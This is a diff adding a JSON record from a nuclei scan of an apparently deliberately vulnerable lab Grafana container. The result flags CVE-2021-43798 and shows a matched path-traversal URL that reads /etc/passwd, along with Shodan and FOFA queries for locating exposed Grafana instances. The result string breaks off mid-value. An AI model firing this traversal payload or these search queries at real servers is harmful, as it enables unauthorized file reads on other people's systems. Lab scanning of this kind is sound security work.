@@ -1,0 +1,14 @@
+{
+  "technique": "nuclei",
+  "target": "grafana-vuln",
+  "command": [
+    "nuclei",
+    "-u",
+    "http://grafana-vuln:3000",
+    "-jsonl",
+    "-o",
+    "/root/output/nuclei_grafana-vuln.jsonl",
+    "-silent"
+  ],
+  "result": "{\"template\":\"http/cves/2021/CVE-2021-43798.yaml\",\"template-url\":\"https://cloud.projectdiscovery.io/public/CVE-2021-43798\",\"template-id\":\"CVE-2021-43798\",\"template-path\":\"/root/nuclei-templates/http/cves/2021/CVE-2021-43798.yaml\",\"info\":{\"name\":\"Grafana v8.x - Arbitrary File Read\",\"author\":[\"z0ne\",\"dhiyaneshdk\",\"j4vaovo\"],\"tags\":[\"cve2021\",\"cve\",\"packetstorm\",\"grafana\",\"lfi\",\"vkev\",\"kev\",\"vuln\"],\"description\":\"Grafana versions 8.0.0-beta1 through 8.3.0 are vulnerable to a local directory traversal, allowing access to local files. The vulnerable URL path is `\\u003cgrafana_host_url\\u003e/public/plugins/NAME/`, where NAME is the plugin ID for any installed plugin.\",\"impact\":\"An attacker can read sensitive files on the server, potentially leading to unauthorized access, data leakage, or further exploitation.\\n\",\"reference\":[\"https://github.com/grafana/grafana/security/advisories/GHSA-8pjx-jj86-j47p\",\"https://nosec.org/home/detail/4914.html\",\"https://github.com/jas502n/Grafana-VulnTips\",\"https://nvd.nist.gov/vuln/detail/CVE-2021-43798\",\"http://packetstormsecurity.com/files/165198/Grafana-Arbitrary-File-Reading.html\"],\"severity\":\"high\",\"metadata\":{\"fofa-query\":[\"title=\\\"grafana\\\"\",\"app=\\\"grafana\\\"\"],\"google-query\":\"intitle:\\\"grafana\\\"\",\"max-request\":3,\"product\":\"grafana\",\"shodan-query\":[\"title:\\\"Grafana\\\"\",\"cpe:\\\"cpe:2.3:a:grafana:grafana\\\"\",\"http.title:\\\"grafana\\\"\"],\"vendor\":\"grafana\",\"verified\":\"true\"},\"classification\":{\"cve-id\":[\"cve-2021-43798\"],\"cwe-id\":[\"cwe-22\"],\"cvss-metrics\":\"CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N\",\"cvss-score\":7.5,\"epss-score\":0.88541,\"epss-percentile\":0.99772,\"cpe\":\"cpe:2.3:a:grafana:grafana:*:*:*:*:*:*:*:*\"},\"remediation\":\"Upgrade to patched versions 8.0.7, 8.1.8, 8.2.7, or 8.3.1.\"},\"type\":\"http\",\"host\":\"grafana-vuln\",\"port\":\"3000\",\"scheme\":\"http\",\"url\":\"http://grafana-vuln:3000\",\"matched-at\":\"http://grafana-vuln:3000/public/plugins/annolist/#/../../../../../../../../../../../../../../../../../../etc/passwd\",\"request\":\"GET /public/plugins"
+}
